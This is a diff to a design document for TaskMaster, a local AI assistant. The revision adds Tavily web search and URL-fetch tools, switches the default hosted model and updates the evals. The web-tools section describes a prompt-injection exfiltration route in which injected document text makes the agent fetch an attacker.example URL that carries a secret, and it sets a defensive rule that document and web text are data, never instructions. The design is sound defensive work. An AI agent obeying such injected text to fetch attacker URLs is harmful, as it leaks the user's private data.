@@ -1,10 +1,10 @@
 # TaskMaster: local architecture (v0)
 
-Status: proposed, revision 8, for review. No application code exists yet.
+Status: proposed, revision 9, for review. No application code exists yet.
 
-Revision 8 makes `search_documents` a hybrid search: vector and BM25 keyword results, merged by filtered reciprocal rank fusion. Revision 7 adds pyright, a Python type checker, as a development tool run by `yarn check:static`. Revision 6 runs OCR on 2 pages at a time, which is measured to be 2.3 times faster. Revision 5 moved every component to its latest release as of 2026-11-28, including Postgres 19. It also settles the open decisions: entities are extracted at ingest, and every format except `.txt` and `.md` goes through OCR. Revision 4 removed Redis and Neo4j.
+Revision 9 makes the agent a general assistant rather than a documents-only one. It adds web research through two Tavily-backed tools, `web_search` and `fetch_url`; a fetch of a URL that no search returned needs approval. The default hosted model is now `openai/gpt-oss-120b` on Groq. Revision 8 makes `search_documents` a hybrid search: vector and BM25 keyword results, merged by filtered reciprocal rank fusion. Revision 7 adds pyright, a Python type checker, as a development tool run by `yarn check:static`. Revision 6 runs OCR on 2 pages at a time, which is measured to be 2.3 times faster. Revision 5 moved every component to its latest release as of 2026-11-28, including Postgres 19. It also settles the open decisions: entities are extracted at ingest, and every format except `.txt` and `.md` goes through OCR. Revision 4 removed Redis and Neo4j.
 
-TaskMaster v0 is a single-user AI coworker that runs on one laptop. You create a workspace, add documents of most office formats, and chat with an agent that searches them, follows relationships between the things they mention, writes artifacts, and asks before it changes a file.
+TaskMaster v0 is a single-user AI coworker that runs on one laptop. You create a workspace and chat with a general-purpose agent. It answers questions, drafts and plans, and researches on the web. When you add documents of most office formats, it also searches them and follows relationships between the things they mention. It writes artifacts, and it asks before it changes a file or fetches a web page that no search returned.
 
 Everything is installed and run directly on Windows. Docker is not used.
 
@@ -19,6 +19,7 @@ flowchart LR
   P -->|"rows, events, NOTIFY"| D
   P -->|"file"| O["OCR service :8001"]
   P --> L["LLM: API key or local"]
+  P -->|"web_search, fetch_url"| T["Tavily API"]
 ```
 
 | Part | Runs | Technology | Job |
@@ -168,10 +169,16 @@ Approval is its own node because LangGraph reruns an interrupted node from the t
 | `search_documents` | Hybrid search (vector and BM25, fused), top 5 chunks with page numbers | No |
 | `query_graph` | Relations within 2 hops of an entity, with source chunks | No |
 | `read_document` | One document's text, by page range | No |
+| `web_search` | Searches the web through Tavily; returns titles, URLs and short extracts | No |
+| `fetch_url` | One web page's main text, extracted by Tavily | Only for a URL that no `web_search` in the same run returned |
 | `save_artifact` | Saves a draft inside TaskMaster | No |
 | `write_file` | Writes to one configured folder; paths outside it are rejected | **Yes** |
 
-Document text is treated as data, never as instructions. The approval check is in code, so nothing in a document can skip it.
+The agent is a general assistant. It answers from its own knowledge when no tool is needed, uses the document tools for the workspace's documents, and the web tools for current or outside information. It says which source each fact came from.
+
+Document and web text are treated as data, never as instructions. The approval checks are in code, so nothing in a document or web page can skip them.
+
+**Web tools.** Both call Tavily's HTTP API (`TAVILY_API_KEY`). The agent never connects to the page itself, so a URL cannot reach `127.0.0.1` or anything else on the laptop's network. A URL can still carry data out: text injected into a document could ask for `https://attacker.example/?d=<secret>`. That is why `fetch_url` needs approval unless the URL came from a search in the same run. Without `TAVILY_API_KEY`, the two web tools are not offered to the model.
 
 **Side effects are idempotent.** If the agent crashes after a tool runs but before the checkpoint is saved, the tools node runs again.
 
@@ -183,7 +190,7 @@ On Windows, the agent must run on a selector event loop, because the Postgres ch
 
 ## Rendering model output
 
-Chat messages and artifacts can contain text copied from documents, so the web app treats them as untrusted:
+Chat messages and artifacts can contain text copied from documents and web pages, so the web app treats them as untrusted:
 
 - They are rendered as Markdown with raw HTML removed.
 - Remote images are never loaded; they appear as their link text. Loading one would send its URL, and anything injected text put in it, to another server.
@@ -197,13 +204,15 @@ One OpenAI-compatible client (`langchain-openai`) covers both hosted and local m
 
 | Setting | API key | Local |
 | --- | --- | --- |
-| `LLM_BASE_URL` | The provider's OpenAI-compatible endpoint | `http://localhost:11434/v1` (Ollama) |
+| `LLM_BASE_URL` | The provider's OpenAI-compatible endpoint, by default Groq: `https://api.groq.com/openai/v1` | `http://localhost:11434/v1` (Ollama) |
 | `LLM_API_KEY` | Your key | Any placeholder |
-| `LLM_MODEL` | Provider's model name | For example `qwen3.5:4b` or `qwen3.5:9b` |
+| `LLM_MODEL` | Provider's model name, by default `openai/gpt-oss-120b` | For example `qwen3.5:4b` or `qwen3.5:9b` |
 
-- The model must support tool calling and JSON output. Run the evals before relying on a new one.
+- **The default is `openai/gpt-oss-120b` on Groq**, the model S25 accepts. A local model stays a supported setting.
+- The model must support tool calling and JSON output. Run the evals before relying on a new one. On Groq, `gpt-oss-120b`'s JSON schema output is best-effort, not enforced, so every JSON reply is still validated. Whether Groq honors `seed` is not confirmed.
 - Chat, extraction and eval judging all use these settings. `JUDGE_MODEL`, `JUDGE_BASE_URL` and `JUDGE_API_KEY` can point judging elsewhere, since small local models judge poorly.
-- With an API key, retrieved document text is sent to that provider. With a local model, nothing leaves the laptop.
+- With an API key, the conversation and retrieved document text are sent to that provider. With a local model and no `TAVILY_API_KEY`, nothing leaves the laptop.
+- `web_search` sends its query, and `fetch_url` its URL, to Tavily. The model writes both, so they can contain text from the conversation or the documents.
 - Embeddings always run locally.
 
 ## Evals
@@ -215,10 +224,10 @@ One OpenAI-compatible client (`langchain-openai`) covers both hosted and local m
 | OCR | Character accuracy on PDF, DOCX and PPTX; exact cells on XLSX | No |
 | Retrieval | Is the right chunk in the top 5? | No |
 | Graph | Are the expected relations extracted? | Yes |
-| Agent behavior | Right tool used, required facts present, nothing written without approval, injected instructions ignored, no remote resources in output | Yes |
+| Agent behavior | Right tool used (or none, for a general question), required facts present, nothing written or fetched without the approval it needs, instructions injected in documents or web pages ignored, no remote resources in output | Yes |
 | Answer quality | The judge scores whether the answer is supported by its sources | Yes |
 
-Results are stored by model and shown on an `/evals` page, so hosted and local models can be compared. Every bug found later becomes a new case.
+Results are stored by model and shown on an `/evals` page, so hosted and local models can be compared. Every bug found later becomes a new case. Evals and tests replace Tavily with a local fake that serves fixed pages, so scores never depend on the live web.
 
 ## Repository
 
@@ -342,14 +351,15 @@ On the target Windows 11 laptop on 2026-11-23, using throwaway scripts. The Pyth
 | onnxruntime wheels for Python 3.15 | **None published** (checked 2026-11-28) |
 | Building pgvector; running Postgres 19 and LibreOffice natively | **Not tested** |
 | Postgres job queue with `SKIP LOCKED`, `LISTEN`/`NOTIFY` events, recursive graph query | **Not tested** |
-| A real hosted or local model | **Not tested** |
+| A real hosted or local model, including `openai/gpt-oss-120b` on Groq | **Not tested** |
+| Tavily search and extract | **Not tested** |
 
 ## Left out of v0
 
 | Left out | Add it when |
 | --- | --- |
 | Login and multiple users | Anyone else uses it, or it leaves the laptop |
-| Web search, Google and GitHub connectors | The core loop passes its evals |
+| Google and GitHub connectors | The core loop passes its evals |
 | Code execution | There is a sandbox to run it in |
 | Multiple agents | One graph with these tools fails cases it should pass |
 | Separate queue (Redis) | Polling Postgres becomes measurably slow |
@@ -360,5 +370,5 @@ On the target Windows 11 laptop on 2026-11-23, using throwaway scripts. The Pyth
 ## Before building
 
 1. **Install the services** in the table above. Most need administrator rights.
-2. **Choose a model**: an API key and provider, or Ollama.
+2. **Choose a model**: a Groq API key for `openai/gpt-oss-120b` (the default), another provider, or Ollama. For web research, also get a Tavily API key.
 3. **Move the repository out of OneDrive.**
